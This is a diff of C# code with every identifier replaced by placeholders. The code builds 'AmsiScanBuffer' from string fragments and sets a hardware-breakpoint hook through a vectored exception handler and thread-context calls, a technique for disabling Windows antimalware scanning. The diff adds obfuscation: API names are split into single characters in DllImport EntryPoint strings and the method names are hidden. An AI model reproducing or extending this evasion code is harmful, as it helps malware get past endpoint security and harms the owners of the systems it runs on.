@@ -16,8 +16,8 @@ namespace template_var_name_117
         static string template_var_name_0 = "msi";
         static string template_var_name_1 = "anB";
         static string template_var_name_2 = "ff";
-        static IntPtr template_var_name_3 = template_var_name_11.LoadLibrary("a" + template_var_name_0 + ".dll");
-        static IntPtr template_var_name_4 = template_var_name_11.GetProcAddress(template_var_name_3, "A" + template_var_name_0 + "Sc" + template_var_name_1 + "u" + template_var_name_2 + "er");
+        static IntPtr template_var_name_3 = template_var_name_11.template_var_name_124("a" + template_var_name_0 + ".dll");
+        static IntPtr template_var_name_4 = template_var_name_11.template_var_name_123(template_var_name_3, "A" + template_var_name_0 + "Sc" + template_var_name_1 + "u" + template_var_name_2 + "er");
         static IntPtr template_var_name_5 = Marshal.AllocHGlobal(Marshal.SizeOf(typeof(template_var_name_11.template_var_name_104)));
         
         public static void template_var_name_115()
@@ -27,15 +27,15 @@ namespace template_var_name_117
             template_var_name_6.template_var_name_65 = template_var_name_11.template_var_name_31.template_var_name_39;
 
             MethodInfo template_var_name_7 = typeof(template_var_name_118).GetMethod("template_var_name_119", BindingFlags.Static | BindingFlags.Public);
-            IntPtr template_var_name_8 = template_var_name_11.AddVectoredExceptionHandler(1, template_var_name_7.MethodHandle.GetFunctionPointer());
+            IntPtr template_var_name_8 = template_var_name_11.template_var_name_125(1, template_var_name_7.MethodHandle.GetFunctionPointer());
             
             Marshal.StructureToPtr(template_var_name_6, template_var_name_5, true);
-            bool template_var_name_9 = template_var_name_11.GetThreadContext((IntPtr)(-2), template_var_name_5);
+            bool template_var_name_9 = template_var_name_11.template_var_name_122((IntPtr)(-2), template_var_name_5);
             template_var_name_6 = (template_var_name_11.template_var_name_104)Marshal.PtrToStructure(template_var_name_5, typeof(template_var_name_11.template_var_name_104));
 
             template_var_name_10(template_var_name_6, template_var_name_4, 0);
 
-            template_var_name_11.SetThreadContext((IntPtr)(-2), template_var_name_5);
+            template_var_name_11.template_var_name_121((IntPtr)(-2), template_var_name_5);
 
         }
         
@@ -111,17 +111,17 @@ namespace template_var_name_117
         public const UInt32 template_var_name_29 = 0x80000004;
         public const Int32 template_var_name_30 = 0;
 
-        [DllImport("kernel32.dll", SetLastError = true)]
-        public static extern bool SetThreadContext(IntPtr hThread, IntPtr lpContext);
-        [DllImport("kernel32.dll", SetLastError = true)]
-        public static extern bool GetThreadContext(IntPtr hThread, IntPtr lpContext);
-        [DllImport("kernel32.dll", SetLastError = true)]
-        public static extern IntPtr GetProcAddress(IntPtr hModule, string procName);
-        [DllImport("kernel32", SetLastError = true, CharSet = CharSet.Ansi)]
-        public static extern IntPtr LoadLibrary([MarshalAs(UnmanagedType.LPStr)] string lpFileName);
+        [DllImport("kernel32.dll", EntryPoint = "S"+"e"+"t"+"T"+"h"+"r"+"e"+"a"+"d"+"C"+"o"+"n"+"t"+"e"+"x"+"t", SetLastError = true)]
+        public static extern bool template_var_name_121(IntPtr hThread, IntPtr lpContext);
+        [DllImport("kernel32.dll", EntryPoint = "G"+"e"+"t"+"T"+"h"+"r"+"e"+"a"+"d"+"C"+"o"+"n"+"t"+"e"+"x"+"t", SetLastError = true)]
+        public static extern bool template_var_name_122(IntPtr hThread, IntPtr lpContext);
+        [DllImport("kernel32.dll", EntryPoint = "G"+"e"+"t"+"P"+"r"+"o"+"c"+"A"+"d"+"d"+"r"+"e"+"s"+"s", SetLastError = true)]
+        public static extern IntPtr template_var_name_123(IntPtr hModule, string procName);
+        [DllImport("kernel32", EntryPoint = "L"+"o"+"a"+"d"+"L"+"i"+"b"+"r"+"a"+"r"+"y", SetLastError = true, CharSet = CharSet.Ansi)]
+        public static extern IntPtr template_var_name_124([MarshalAs(UnmanagedType.LPStr)] string lpFileName);
 
-        [DllImport("Kernel32.dll")]
-        public static extern IntPtr AddVectoredExceptionHandler(uint First, IntPtr template_var_name_119);
+        [DllImport("Kernel32.dll", EntryPoint = "A"+"d"+"d"+"V"+"e"+"c"+"t"+"o"+"r"+"e"+"d"+"E"+"x"+"c"+"e"+"p"+"t"+"i"+"o"+"n"+"H"+"a"+"n"+"d"+"l"+"e"+"r")]
+        public static extern IntPtr template_var_name_125(uint First, IntPtr template_var_name_119);
         [Flags]
         public enum template_var_name_31 : uint
         {
